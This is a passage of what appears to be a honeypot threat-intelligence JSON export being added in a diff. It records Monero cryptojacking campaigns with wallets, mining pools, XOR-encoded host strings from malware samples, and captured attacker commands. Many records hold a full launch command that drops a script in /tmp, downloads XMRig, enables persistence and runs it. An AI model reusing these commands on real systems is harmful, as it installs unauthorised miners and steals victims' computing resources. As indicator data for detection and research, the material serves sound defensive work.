+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "faa2d7bd3fdbbc72a47b9089b2e59cc2c6b60b33781debe1fcad34d54ea787a3",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "fac02194cd7deb481d16e970e0d7a6d88f85cd758dd34fb7cff5fcfe1e1e375b",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "fbb311b0df4eca8bcb1ff429d8c2903f0582c4332cbcaeee768053ace89e9db8",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "fdc54d0e4bf1fa5247ef7801c0143c9ff55326ed853f2144b4f9f64a7a5b0de6",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        },
+        {
+          "sha256": "ff727e01b90dab5bd1ff00d9aa67a1a634a61462dec4a6b82b13f02eb5949c64",
+          "encoding": "xor_5a",
+          "offset": 1390912,
+          "address": "89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heam",
+          "context": "b'ZZZ\\xda\\xdaZZZZZZ\\xdaP\\xdaZZZZZZPZZ\\xdaZZZ\\xda\\xdb\\xdaZ\\xdaZZZ\\xda\\xda\\xdaZZZZZ\\xda[ZZ\\xdaZZZZR\\xdaZ\\xdaZZZ\\xda89PNDJssF3RbL6m7aSydYB4tLrvjZ28Cr8n4LucmFHat8botWkWr6oDPEaSHfeZn4wfA3dC5QsE7nZV1P6tE81sK2i9heamZ169.58.248.162ZZ5.189.149.171ZZZproject0.ccZZZZZ\\xa5\\xa5\\xa5\\xa5ZZZZZZZZZZZZ[ZZZZZZZZZZZZZZZYZZZ[ZZZ]ZZZZZZZYZZ'"
+        }
+      ]
+    },
+    {
+      "wallet": "43cLb4E2oLf3mfy9SZbKHvSxDVm3X7rxVcLCzBt4BdHjEud7YasW5f7AnQR7oBSx9s83Muo4FnyZoXs5j1opAn2yASGdLoX",
+      "validation": {
+        "valid": true,
+        "prefix": 18,
+        "decoded_bytes": 69,
+        "checksum": "a239eaa6",
+        "expected": "a239eaa6"
+      },
+      "group": "Miner-capable akbarniga.x86_64 payload",
+      "destinations": [
+        "pool.supportxmr.com:3333"
+      ],
+      "sample_count": 1,
+      "sample_sha256": [
+        "3afe4a4e7a6c51b32f6dfed59064e78e4e50efa55b1434829386d848a22bbf9a"
+      ],
+      "sighting_records": 1,
+      "sensor_count": 1,
+      "first_seen": "2026-11-02 13:25:31.304524+00:00",
+      "last_seen": "2026-11-02 13:25:31.304524+00:00",
+      "note": "Compiled fallback wallet and pool. Static branch analysis shows these defaults are selected if runtime values are empty. Overrides are possible.",
+      "evidence": [
+        {
+          "sha256": "3afe4a4e7a6c51b32f6dfed59064e78e4e50efa55b1434829386d848a22bbf9a",
+          "encoding": "ascii",
+          "offset": 1593296,
+          "address": "43cLb4E2oLf3mfy9SZbKHvSxDVm3X7rxVcLCzBt4BdHjEud7YasW5f7AnQR7oBSx9s83Muo4FnyZoXs5j1opAn2yASGdLoX",
+          "context": "b'\\x00,\\x00kworker\\x00cannot write xmrig config\\x00cannot start xmrig\\x00%d\\n\\x0043cLb4E2oLf3mfy9SZbKHvSxDVm3X7rxVcLCzBt4BdHjEud7YasW5f7AnQR7oBSx9s83Muo4FnyZoXs5j1opAn2yASGdLoX\\x00{\"api\":{\"id\":null,\"worker-id\":null},\"http\":{\"enabled\":false},\"autosave\":false,\"background\":false,\"c'"
+        }
+      ]
+    },
+    {
+      "wallet": "4ALMv7Z7Vn2YoJX89ccULYCukCefUKjSyMC1rWkVCWTB8G18Grue3hkgnbiDrCgr66TkdxnitVfyrXfxU9PhjvKMLomGLAH",
+      "validation": {
+        "valid": true,
+        "prefix": 18,
+        "decoded_bytes": 69,
+        "checksum": "8dcfdc5e",
+        "expected": "8dcfdc5e"
+      },
+      "group": ".b0s variant",
+      "destinations": [
+        "fvbi.cc:443",
+        "130.12.182.19:443",
+        "pool-fr.supportxmr.com:5555",
+        "pool-phx.supportxmr.com:5555",
+        "pool-nyc.supportxmr.com:5555",
+        "pool-hk.supportxmr.com:5555",
+        "pool-sg.supportxmr.com:5555",
+        "pool-aus.supportxmr.com:5555",
+        "pool-ca.supportxmr.com:5555"
+      ],
+      "sample_count": 1,
+      "sample_sha256": [
+        "fba55fd42a6cb14c417c3922d09fbcd105bdce13aff48ef908e6a201174a535d"
+      ],
+      "sighting_records": 618,
+      "sensor_count": 19,
+      "first_seen": "2026-10-27 21:23:49.280113+00:00",
+      "last_seen": "2026-11-03 19:46:14.949016+00:00",
+      "note": "Plaintext wallet in embedded pool configuration. Primary host names use XOR 0x5a. Configured pass is b0s, donate-level is 0.",
+      "evidence": [
+        {
+          "sha256": "fba55fd42a6cb14c417c3922d09fbcd105bdce13aff48ef908e6a201174a535d",
+          "encoding": "ascii",
+          "offset": 1358401,
+          "address": "4ALMv7Z7Vn2YoJX89ccULYCukCefUKjSyMC1rWkVCWTB8G18Grue3hkgnbiDrCgr66TkdxnitVfyrXfxU9PhjvKMLomGLAH",
+          "context": "b'\\n        {\\n            \"url\": \"\\x00:443\",\\n            \"user\": \"4ALMv7Z7Vn2YoJX89ccULYCukCefUKjSyMC1rWkVCWTB8G18Grue3hkgnbiDrCgr66TkdxnitVfyrXfxU9PhjvKMLomGLAH\",\\n            \"pass\": \"b0s\",\\n            \"keepalive\": true,\\n            \"enabled\": true,\\n          '"
+        },
+        {
+          "sha256": "fba55fd42a6cb14c417c3922d09fbcd105bdce13aff48ef908e6a201174a535d",
+          "encoding": "ascii",
+          "offset": 1358718,
+          "address": "4ALMv7Z7Vn2YoJX89ccULYCukCefUKjSyMC1rWkVCWTB8G18Grue3hkgnbiDrCgr66TkdxnitVfyrXfxU9PhjvKMLomGLAH",
+          "context": "b'\\n        {\\n            \"url\": \"\\x00:443\",\\n            \"user\": \"4ALMv7Z7Vn2YoJX89ccULYCukCefUKjSyMC1rWkVCWTB8G18Grue3hkgnbiDrCgr66TkdxnitVfyrXfxU9PhjvKMLomGLAH\",\\n            \"pass\": \"b0s\",\\n            \"keepalive\": true,\\n            \"enabled\": true,\\n          '"
+        },
+        {
+          "sha256": "fba55fd42a6cb14c417c3922d09fbcd105bdce13aff48ef908e6a201174a535d",
+          "encoding": "ascii",
+          "offset": 1359057,
+          "address": "4ALMv7Z7Vn2YoJX89ccULYCukCefUKjSyMC1rWkVCWTB8G18Grue3hkgnbiDrCgr66TkdxnitVfyrXfxU9PhjvKMLomGLAH",
+          "context": "b' \"url\": \"pool-fr.supportxmr.com:5555\",\\n            \"user\": \"4ALMv7Z7Vn2YoJX89ccULYCukCefUKjSyMC1rWkVCWTB8G18Grue3hkgnbiDrCgr66TkdxnitVfyrXfxU9PhjvKMLomGLAH\",\\n            \"pass\": \"b0s\",\\n            \"keepalive\": true,\\n            \"algo\": \"rx/0\"\\n        },\\n '"
+        },
+        {
+          "sha256": "fba55fd42a6cb14c417c3922d09fbcd105bdce13aff48ef908e6a201174a535d",
+          "encoding": "ascii",
+          "offset": 1359333,
+          "address": "4ALMv7Z7Vn2YoJX89ccULYCukCefUKjSyMC1rWkVCWTB8G18Grue3hkgnbiDrCgr66TkdxnitVfyrXfxU9PhjvKMLomGLAH",
+          "context": "b'\"url\": \"pool-phx.supportxmr.com:5555\",\\n            \"user\": \"4ALMv7Z7Vn2YoJX89ccULYCukCefUKjSyMC1rWkVCWTB8G18Grue3hkgnbiDrCgr66TkdxnitVfyrXfxU9PhjvKMLomGLAH\",\\n            \"pass\": \"b0s\",\\n            \"keepalive\": true,\\n            \"algo\": \"rx/0\"\\n        },\\n '"
+        },
+        {
+          "sha256": "fba55fd42a6cb14c417c3922d09fbcd105bdce13aff48ef908e6a201174a535d",
+          "encoding": "ascii",
+          "offset": 1359609,
+          "address": "4ALMv7Z7Vn2YoJX89ccULYCukCefUKjSyMC1rWkVCWTB8G18Grue3hkgnbiDrCgr66TkdxnitVfyrXfxU9PhjvKMLomGLAH",
+          "context": "b'\"url\": \"pool-nyc.supportxmr.com:5555\",\\n            \"user\": \"4ALMv7Z7Vn2YoJX89ccULYCukCefUKjSyMC1rWkVCWTB8G18Grue3hkgnbiDrCgr66TkdxnitVfyrXfxU9PhjvKMLomGLAH\",\\n            \"pass\": \"b0s\",\\n            \"keepalive\": true,\\n            \"algo\": \"rx/0\"\\n        },\\n '"
+        },
+        {
+          "sha256": "fba55fd42a6cb14c417c3922d09fbcd105bdce13aff48ef908e6a201174a535d",
+          "encoding": "ascii",
+          "offset": 1359884,
+          "address": "4ALMv7Z7Vn2YoJX89ccULYCukCefUKjSyMC1rWkVCWTB8G18Grue3hkgnbiDrCgr66TkdxnitVfyrXfxU9PhjvKMLomGLAH",
+          "context": "b' \"url\": \"pool-hk.supportxmr.com:5555\",\\n            \"user\": \"4ALMv7Z7Vn2YoJX89ccULYCukCefUKjSyMC1rWkVCWTB8G18Grue3hkgnbiDrCgr66TkdxnitVfyrXfxU9PhjvKMLomGLAH\",\\n            \"pass\": \"b0s\",\\n            \"keepalive\": true,\\n            \"algo\": \"rx/0\"\\n        },\\n '"
+        },
+        {
+          "sha256": "fba55fd42a6cb14c417c3922d09fbcd105bdce13aff48ef908e6a201174a535d",
+          "encoding": "ascii",
+          "offset": 1360159,
+          "address": "4ALMv7Z7Vn2YoJX89ccULYCukCefUKjSyMC1rWkVCWTB8G18Grue3hkgnbiDrCgr66TkdxnitVfyrXfxU9PhjvKMLomGLAH",
+          "context": "b' \"url\": \"pool-sg.supportxmr.com:5555\",\\n            \"user\": \"4ALMv7Z7Vn2YoJX89ccULYCukCefUKjSyMC1rWkVCWTB8G18Grue3hkgnbiDrCgr66TkdxnitVfyrXfxU9PhjvKMLomGLAH\",\\n            \"pass\": \"b0s\",\\n            \"keepalive\": true,\\n            \"algo\": \"rx/0\"\\n        },\\n '"
+        },
+        {
+          "sha256": "fba55fd42a6cb14c417c3922d09fbcd105bdce13aff48ef908e6a201174a535d",
+          "encoding": "ascii",
+          "offset": 1360435,
+          "address": "4ALMv7Z7Vn2YoJX89ccULYCukCefUKjSyMC1rWkVCWTB8G18Grue3hkgnbiDrCgr66TkdxnitVfyrXfxU9PhjvKMLomGLAH",
+          "context": "b'\"url\": \"pool-aus.supportxmr.com:5555\",\\n            \"user\": \"4ALMv7Z7Vn2YoJX89ccULYCukCefUKjSyMC1rWkVCWTB8G18Grue3hkgnbiDrCgr66TkdxnitVfyrXfxU9PhjvKMLomGLAH\",\\n            \"pass\": \"b0s\",\\n            \"keepalive\": true,\\n            \"algo\": \"rx/0\"\\n        },\\n '"
+        },
+        {
+          "sha256": "fba55fd42a6cb14c417c3922d09fbcd105bdce13aff48ef908e6a201174a535d",
+          "encoding": "ascii",
+          "offset": 1360710,
+          "address": "4ALMv7Z7Vn2YoJX89ccULYCukCefUKjSyMC1rWkVCWTB8G18Grue3hkgnbiDrCgr66TkdxnitVfyrXfxU9PhjvKMLomGLAH",
+          "context": "b' \"url\": \"pool-ca.supportxmr.com:5555\",\\n            \"user\": \"4ALMv7Z7Vn2YoJX89ccULYCukCefUKjSyMC1rWkVCWTB8G18Grue3hkgnbiDrCgr66TkdxnitVfyrXfxU9PhjvKMLomGLAH\",\\n            \"pass\": \"b0s\",\\n            \"keepalive\": true,\\n            \"algo\": \"rx/0\"\\n        }\\n  '"
+        }
+      ]
+    },
+    {
+      "wallet": "86dUB9nfevZBA63EEQ4bAvhpmohm6kwFXDNZu5L2HfryLbc9qjq2JRMaugzFHc62NabNLtns38a41DiFWEzuKoCnFq13nUS",
+      "validation": {
+        "valid": true,
+        "prefix": 42,
+        "decoded_bytes": 69,
+        "checksum": "6ce06f5b",
+        "expected": "6ce06f5b"
+      },
+      "group": "XMR deployment/redirection scripts",
+      "destinations": [
+        "pool.hashvault.pro:443"
+      ],
+      "sample_count": 6,
+      "sample_sha256": [
+        "5eed9f44aff729d07fab4522c5ee96db2036b9b72c9d5018c8bd04133a4a68dd",
+        "72a51d7cbdd8fca460b1e2db4bbf694cbf059dcb923b0c84b04c38fa080a7b90",
+        "d272e9893b3e529f5ee5b96bcad870a165478cc795af8936f052a76c27f0c47e",
+        "f5005fe577717b015876e2eab66001353442bed7db6bf66cc8e9d5f7e12f7f8b",
+        "fdd06d4d31a11443cfa8a8f5cc916aa67b9f708869a5ba49d9f541bbb633f1d4",
+        "fe9e192549f64a746ff9c5dce338af9e8348293de5662cd5a418f6282e0d122f"
+      ],
+      "sighting_records": 14,
+      "sensor_count": 1,
+      "first_seen": "2026-10-30 22:41:04.126151+00:00",
+      "last_seen": "2026-11-02 17:27:26.904149+00:00",
+      "note": "Wallet supplied as ADDR and destination as POOL in captured launch commands. PTLS=1 requests TLS. Six script hashes and fourteen sessions.",
+      "evidence": [
+        {
+          "id": 33275176,
+          "sensor": "hp-vultr-ams-01",
+          "session": "0074ecfc4fed",
+          "occurred": "2026-10-30 22:39:54.557575+00:00",
+          "src_ip": "158.178.158.86",
+          "command": "umask 077; cat > '/tmp/.xmrp.22.1816144' && ADDR='86dUB9nfevZBA63EEQ4bAvhpmohm6kwFXDNZu5L2HfryLbc9qjq2JRMaugzFHc62NabNLtns38a41DiFWEzuKoCnFq13nUS' POOL='pool.hashvault.pro:443' PTLS='1' RIG='rig' HINT='50' THREADS='4' DO_XMRIG='1' PERSIST='1' SMODE='auto' URL64='https://github.com/xmrig/xmrig/releases/download/v6.22.2/xmrig-6.22.2-linux-static-x64.tar.gz' URLARM='https://github.com/xmrig/xmrig/releases/download/v6.22.2/xmrig-6.22.2-linux-static-arm64.tar.gz' bash '/tmp/.xmrp.22.1816144'; r=$?; rm -f '/tmp/.xmrp.22.1816144'; exit $r"
+        },
+        {
+          "id": 40036967,
+          "sensor": "hp-vultr-ams-01",
+          "session": "05da273b5d2a",
+          "occurred": "2026-11-01 12:00:52.142022+00:00",
+          "src_ip": "158.178.158.86",
+          "command": "umask 077; cat > '/tmp/.xmrp.22.299802' && ADDR='86dUB9nfevZBA63EEQ4bAvhpmohm6kwFXDNZu5L2HfryLbc9qjq2JRMaugzFHc62NabNLtns38a41DiFWEzuKoCnFq13nUS' POOL='pool.hashvault.pro:443' PTLS='1' RIG='rig' HINT='50' THREADS='4' DO_XMRIG='1' PERSIST='1' SMODE='auto' URL64='https://github.com/xmrig/xmrig/releases/download/v6.26.0/xmrig-6.26.0-linux-static-x64.tar.gz' URLARM='https://github.com/xmrig/xmrig/releases/download/v6.22.2/xmrig-6.22.2-linux-static-arm64.tar.gz' SHA64='fc6f8ae5f64e4f17481f7e3be29a1c56949f216a998414188003eae1db20c9e5' PAYT='360' DO_BUILD='1' sh '/tmp/.xmrp.22.299802'; r=$?; rm -f '/tmp/.xmrp.22.299802'; exit $r"
+        },
+        {
+          "id": 45166344,
+          "sensor": "hp-vultr-ams-01",
+          "session": "08bbca4be430",
+          "occurred": "2026-11-02 17:26:19.766943+00:00",
+          "src_ip": "158.178.158.86",
+          "command": "umask 077; cat > '/tmp/.xmrp.22.1850272' && ADDR='86dUB9nfevZBA63EEQ4bAvhpmohm6kwFXDNZu5L2HfryLbc9qjq2JRMaugzFHc62NabNLtns38a41DiFWEzuKoCnFq13nUS' POOL='pool.hashvault.pro:443' PTLS='1' RIG='rig' HINT='50' THREADS='4' DO_XMRIG='1' PERSIST='1' SMODE='auto' URL64='https://github.com/xmrig/xmrig/releases/download/v6.26.0/xmrig-6.26.0-linux-static-x64.tar.gz' URLARM='https://github.com/xmrig/xmrig/releases/download/v6.22.2/xmrig-6.22.2-linux-static-arm64.tar.gz' SHA64='fc6f8ae5f64e4f17481f7e3be29a1c56949f216a998414188003eae1db20c9e5' PAYT='360' DO_BUILD='1' bash '/tmp/.xmrp.22.1850272'; r=$?; rm -f '/tmp/.xmrp.22.1850272'; exit $r"
+        },
+        {
+          "id": 34499697,
+          "sensor": "hp-vultr-ams-01",
+          "session": "1b29b9a144d1",
+          "occurred": "2026-10-31 00:40:46.637054+00:00",
+          "src_ip": "158.178.158.86",
+          "command": "umask 077; cat > '/tmp/.xmrp.22.2199475' && ADDR='86dUB9nfevZBA63EEQ4bAvhpmohm6kwFXDNZu5L2HfryLbc9qjq2JRMaugzFHc62NabNLtns38a41DiFWEzuKoCnFq13nUS' POOL='pool.hashvault.pro:443' PTLS='1' RIG='rig' HINT='50' THREADS='4' DO_XMRIG='1' PERSIST='1' SMODE='auto' URL64='https://github.com/xmrig/xmrig/releases/download/v6.22.2/xmrig-6.22.2-linux-static-x64.tar.gz' URLARM='https://github.com/xmrig/xmrig/releases/download/v6.22.2/xmrig-6.22.2-linux-static-arm64.tar.gz' sh '/tmp/.xmrp.22.2199475'; r=$?; rm -f '/tmp/.xmrp.22.2199475'; exit $r"
+        },
+        {
+          "id": 34499684,
+          "sensor": "hp-vultr-ams-01",
+          "session": "4d5790dfa25c",
+          "occurred": "2026-10-31 00:40:45.543288+00:00",
+          "src_ip": "158.178.158.86",
+          "command": "umask 077; cat > '/tmp/.xmrp.22.2199475' && ADDR='86dUB9nfevZBA63EEQ4bAvhpmohm6kwFXDNZu5L2HfryLbc9qjq2JRMaugzFHc62NabNLtns38a41DiFWEzuKoCnFq13nUS' POOL='pool.hashvault.pro:443' PTLS='1' RIG='rig' HINT='50' THREADS='4' DO_XMRIG='1' PERSIST='1' SMODE='auto' URL64='https://github.com/xmrig/xmrig/releases/download/v6.22.2/xmrig-6.22.2-linux-static-x64.tar.gz' URLARM='https://github.com/xmrig/xmrig/releases/download/v6.22.2/xmrig-6.22.2-linux-static-arm64.tar.gz' bash '/tmp/.xmrp.22.2199475'; r=$?; rm -f '/tmp/.xmrp.22.2199475'; exit $r"
+        },
+        {
+          "id": 33275189,
+          "sensor": "hp-vultr-ams-01",
+          "session": "4f3fdf62dad1",
+          "occurred": "2026-10-30 22:39:56.729840+00:00",
+          "src_ip": "158.178.158.86",
+          "command": "umask 077; cat > '/tmp/.xmrp.22.1816144' && ADDR='86dUB9nfevZBA63EEQ4bAvhpmohm6kwFXDNZu5L2HfryLbc9qjq2JRMaugzFHc62NabNLtns38a41DiFWEzuKoCnFq13nUS' POOL='pool.hashvault.pro:443' PTLS='1' RIG='rig' HINT='50' THREADS='4' DO_XMRIG='1' PERSIST='1' SMODE='auto' URL64='https://github.com/xmrig/xmrig/releases/download/v6.22.2/xmrig-6.22.2-linux-static-x64.tar.gz' URLARM='https://github.com/xmrig/xmrig/releases/download/v6.22.2/xmrig-6.22.2-linux-static-arm64.tar.gz' sh '/tmp/.xmrp.22.1816144'; r=$?; rm -f '/tmp/.xmrp.22.1816144'; exit $r"
+        },
+        {
+          "id": 39844601,
+          "sensor": "hp-vultr-ams-01",
+          "session": "516a9a775513",
+          "occurred": "2026-11-01 10:26:36.199012+00:00",
+          "src_ip": "158.178.158.86",
+          "command": "umask 077; cat > '/tmp/.xmrp.22.4163632' && ADDR='86dUB9nfevZBA63EEQ4bAvhpmohm6kwFXDNZu5L2HfryLbc9qjq2JRMaugzFHc62NabNLtns38a41DiFWEzuKoCnFq13nUS' POOL='pool.hashvault.pro:443' PTLS='1' RIG='rig' HINT='50' THREADS='4' DO_XMRIG='1' PERSIST='1' SMODE='auto' URL64='https://github.com/xmrig/xmrig/releases/download/v6.26.0/xmrig-6.26.0-linux-static-x64.tar.gz' URLARM='https://github.com/xmrig/xmrig/releases/download/v6.22.2/xmrig-6.22.2-linux-static-arm64.tar.gz' SHA64='fc6f8ae5f64e4f17481f7e3be29a1c56949f216a998414188003eae1db20c9e5' PAYT='360' DO_BUILD='1' sh '/tmp/.xmrp.22.4163632'; r=$?; rm -f '/tmp/.xmrp.22.4163632'; exit $r"
+        },
+        {
+          "id": 40036979,
+          "sensor": "hp-vultr-ams-01",
+          "session": "5b9cecfe4a63",
+          "occurred": "2026-11-01 12:00:52.855878+00:00",
+          "src_ip": "158.178.158.86",
+          "command": "umask 077; cat > '/tmp/.xmrp.22.299802' && ADDR='86dUB9nfevZBA63EEQ4bAvhpmohm6kwFXDNZu5L2HfryLbc9qjq2JRMaugzFHc62NabNLtns38a41DiFWEzuKoCnFq13nUS' POOL='pool.hashvault.pro:443' PTLS='1' RIG='rig' HINT='50' THREADS='4' DO_XMRIG='1' PERSIST='1' SMODE='auto' URL64='https://github.com/xmrig/xmrig/releases/download/v6.26.0/xmrig-6.26.0-linux-static-x64.tar.gz' URLARM='https://github.com/xmrig/xmrig/releases/download/v6.22.2/xmrig-6.22.2-linux-static-arm64.tar.gz' SHA64='fc6f8ae5f64e4f17481f7e3be29a1c56949f216a998414188003eae1db20c9e5' PAYT='360' DO_BUILD='1' bash '/tmp/.xmrp.22.299802'; r=$?; rm -f '/tmp/.xmrp.22.299802'; exit $r"
+        },
+        {
+          "id": 35399423,
+          "sensor": "hp-vultr-ams-01",
+          "session": "64675d713c47",
+          "occurred": "2026-10-31 08:50:16.596922+00:00",
+          "src_ip": "158.178.158.86",
+          "command": "umask 077; cat > '/tmp/.xmrp.22.3942860' && ADDR='86dUB9nfevZBA63EEQ4bAvhpmohm6kwFXDNZu5L2HfryLbc9qjq2JRMaugzFHc62NabNLtns38a41DiFWEzuKoCnFq13nUS' POOL='pool.hashvault.pro:443' PTLS='1' RIG='rig' HINT='50' THREADS='4' DO_XMRIG='1' PERSIST='1' SMODE='auto' URL64='https://github.com/xmrig/xmrig/releases/download/v6.26.0/xmrig-6.26.0-linux-static-x64.tar.gz' URLARM='https://github.com/xmrig/xmrig/releases/download/v6.22.2/xmrig-6.22.2-linux-static-arm64.tar.gz' SHA64='fc6f8ae5f64e4f17481f7e3be29a1c56949f216a998414188003eae1db20c9e5' sh '/tmp/.xmrp.22.3942860'; r=$?; rm -f '/tmp/.xmrp.22.3942860'; exit $r"
+        },
+        {
+          "id": 35397601,
+          "sensor": "hp-vultr-ams-01",
+          "session": "646df86d8ab8",
+          "occurred": "2026-10-31 08:49:15.132565+00:00",
+          "src_ip": "158.178.158.86",
+          "command": "umask 077; cat > '/tmp/.xmrp.22.3940158' && ADDR='86dUB9nfevZBA63EEQ4bAvhpmohm6kwFXDNZu5L2HfryLbc9qjq2JRMaugzFHc62NabNLtns38a41DiFWEzuKoCnFq13nUS' POOL='pool.hashvault.pro:443' PTLS='1' RIG='rig' HINT='50' THREADS='4' DO_XMRIG='1' PERSIST='1' SMODE='auto' URL64='https://github.com/xmrig/xmrig/releases/download/v6.26.0/xmrig-6.26.0-linux-static-x64.tar.gz' URLARM='https://github.com/xmrig/xmrig/releases/download/v6.22.2/xmrig-6.22.2-linux-static-arm64.tar.gz' SHA64='fc6f8ae5f64e4f17481f7e3be29a1c56949f216a998414188003eae1db20c9e5' sh '/tmp/.xmrp.22.3940158'; r=$?; rm -f '/tmp/.xmrp.22.3940158'; exit $r"
+        },
+        {
+          "id": 35397588,
+          "sensor": "hp-vultr-ams-01",
+          "session": "706e3ce109ae",
+          "occurred": "2026-10-31 08:49:14.135305+00:00",
+          "src_ip": "158.178.158.86",
+          "command": "umask 077; cat > '/tmp/.xmrp.22.3940158' && ADDR='86dUB9nfevZBA63EEQ4bAvhpmohm6kwFXDNZu5L2HfryLbc9qjq2JRMaugzFHc62NabNLtns38a41DiFWEzuKoCnFq13nUS' POOL='pool.hashvault.pro:443' PTLS='1' RIG='rig' HINT='50' THREADS='4' DO_XMRIG='1' PERSIST='1' SMODE='auto' URL64='https://github.com/xmrig/xmrig/releases/download/v6.26.0/xmrig-6.26.0-linux-static-x64.tar.gz' URLARM='https://github.com/xmrig/xmrig/releases/download/v6.22.2/xmrig-6.22.2-linux-static-arm64.tar.gz' SHA64='fc6f8ae5f64e4f17481f7e3be29a1c56949f216a998414188003eae1db20c9e5' bash '/tmp/.xmrp.22.3940158'; r=$?; rm -f '/tmp/.xmrp.22.3940158'; exit $r"
+        },
+        {
+          "id": 39844613,
+          "sensor": "hp-vultr-ams-01",
+          "session": "9a4b4f29af06",
+          "occurred": "2026-11-01 10:26:36.590653+00:00",
+          "src_ip": "158.178.158.86",
+          "command": "umask 077; cat > '/tmp/.xmrp.22.4163632' && ADDR='86dUB9nfevZBA63EEQ4bAvhpmohm6kwFXDNZu5L2HfryLbc9qjq2JRMaugzFHc62NabNLtns38a41DiFWEzuKoCnFq13nUS' POOL='pool.hashvault.pro:443' PTLS='1' RIG='rig' HINT='50' THREADS='4' DO_XMRIG='1' PERSIST='1' SMODE='auto' URL64='https://github.com/xmrig/xmrig/releases/download/v6.26.0/xmrig-6.26.0-linux-static-x64.tar.gz' URLARM='https://github.com/xmrig/xmrig/releases/download/v6.22.2/xmrig-6.22.2-linux-static-arm64.tar.gz' SHA64='fc6f8ae5f64e4f17481f7e3be29a1c56949f216a998414188003eae1db20c9e5' PAYT='360' DO_BUILD='1' bash '/tmp/.xmrp.22.4163632'; r=$?; rm -f '/tmp/.xmrp.22.4163632'; exit $r"
+        },
+        {
+          "id": 35399409,
+          "sensor": "hp-vultr-ams-01",
+          "session": "9aa2b5b8121b",
+          "occurred": "2026-10-31 08:50:15.792800+00:00",
+          "src_ip": "158.178.158.86",
